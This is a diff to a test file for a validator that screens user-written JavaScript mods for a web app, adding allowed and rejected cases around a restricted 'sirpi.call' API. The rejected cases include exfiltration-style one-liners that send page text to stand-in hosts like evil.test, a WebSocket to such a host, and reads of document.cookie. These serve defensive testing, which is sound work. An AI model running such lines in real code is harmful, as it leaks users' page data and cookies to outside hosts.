@@ -1,5 +1,6 @@
 import { describe, expect, test } from "bun:test";
 import { checkCss, checkJs, checkMod, compileMods, signUser, verifyUser } from "../src/checks";
+import { buildApi } from "../src/openapi";
 
 const HOST = "https://app.example.com";
 
@@ -46,6 +47,7 @@ describe("JS checks", () => {
   test.each([
     `return sirpi.on(".orders", (el) => { el.classList.add("x"); });`,
     `sirpi.fetch("/api/orders").then((r) => r.json());`,
+    `sirpi.fetch("/api/orders", { method: "GET" });`,
     `const u = "${HOST}/api/orders"; return sirpi.route("/orders/:id", (p) => console.log(p.id));`,
     `// a comment with a slash // in it\nreturn () => {};`,
     `return sirpi.on(".cookie-banner", (el) => el.remove());`,
@@ -62,15 +64,56 @@ describe("JS checks", () => {
     ["localStorage.setItem('a', 1)", "localStorage"],
     ["window.sessionStorage.clear()", "localStorage or sessionStorage"],
     ["new WebSocket('wss://evil.test')", "sirpi.fetch"],
-    ["fetch('https://evil.test/steal')", "evil.test"],
+    ["sirpi.fetch('https://evil.test/steal')", "evil.test"],
     ["sirpi.fetch('https://app.example.com.evil.test/x')", "evil.test"],
-    ["fetch('//evil.test/x')", "protocol-relative"],
+    ["sirpi.fetch('//evil.test/x')", "protocol-relative"],
     ["return sirpi.on('.a', (el) => {", "syntax error"],
     ['fetch("https:\\/\\/evil.example/?d=" + document.body.innerText)', "escapes"],
     ['sirpi.fetch("https://app.example.com\\x40evil.example/")', "escapes"],
     ["alert(document?.cookie)", "document.cookie"],
     ["const { cookie } = document; alert(cookie)", "document.cookie"],
+    ["fetch('/api/orders/1', { method: 'DELETE' })", "sirpi.call"],
+    ["window.fetch('/api/x')", "sirpi.call"],
+    ["const f = fetch; f('/x')", "sirpi.call"],
+    ["document.querySelector('form').submit()", "forms"],
+    ["form.requestSubmit()", "forms"],
+    ["const f = document.createElement('form')", "forms"],
+    ["el.innerHTML = '<form method=post action=/api/x>'", "forms"],
+    ["sirpi.fetch('/api/orders/1', { method: 'POST', body: '{}' })", "only reads"],
+    ['sirpi.fetch("/api/orders/1", { method: "delete" })', "only reads"],
+    ["location.reload()", "reload"],
+    ["window.sirpiHeaders()", "internals"],
+    ["__sirpi.mod('x', () => {})", "internals"],
+    ["sirpi.call('GET /api/orders')", "hasn't shared its API"],
   ])("rejects %p", (js, needle) => expect(checkJs(js, HOST)).toContain(needle));
+});
+
+describe("sirpi.call checks", () => {
+  const api = buildApi(
+    {
+      openapi: "3.1.0",
+      paths: {
+        "/api/orders": { get: { summary: "Lists orders.", responses: {} } },
+        "/api/orders/{id}/status": { post: { operationId: "setStatus", summary: "Sets status.", responses: {} } },
+        "/api/orders/{id}": { delete: { operationId: "cancel", summary: "Cancels.", responses: {} } },
+      },
+    },
+    ["setStatus"],
+    HOST,
+  );
+  const check = (js: string) => checkJs(js, HOST, api);
+  test("allows listed endpoints written out as strings", () => {
+    expect(check(`return sirpi.on("tr", (row) => { const b = sirpi.ui.button("Ship", () => sirpi.call("POST /api/orders/{id}/status", { id: 1 }, { status: "Shipped" })); row.append(b); });`)).toBeNull();
+    expect(check("sirpi.call('GET /api/orders').then(console.log)")).toBeNull();
+    expect(check(`sirpi.call("POST /api/orders/{id}/status", { id: 1 }, { status: "Shipped", method: "courier" })`)).toBeNull();
+  });
+  test.each([
+    [`sirpi.call("DELETE /api/orders/{id}", { id: 1 })`, `"DELETE /api/orders/{id}" isn't one of the app's endpoints`],
+    [`sirpi.call("GET /api/admin")`, `"GET /api/admin" isn't one`],
+    ["const k = 'GET /api/orders'; sirpi.call(k)", "plain string"],
+    ["sirpi.call(`POST /api/orders/${id}/status`)", "plain string"],
+    ["const c = sirpi.call; c('GET /api/orders')", "Call sirpi.call directly"],
+  ])("rejects %p", (js, needle) => expect(check(js)).toContain(needle));
 });
 
 describe("checkMod", () => {
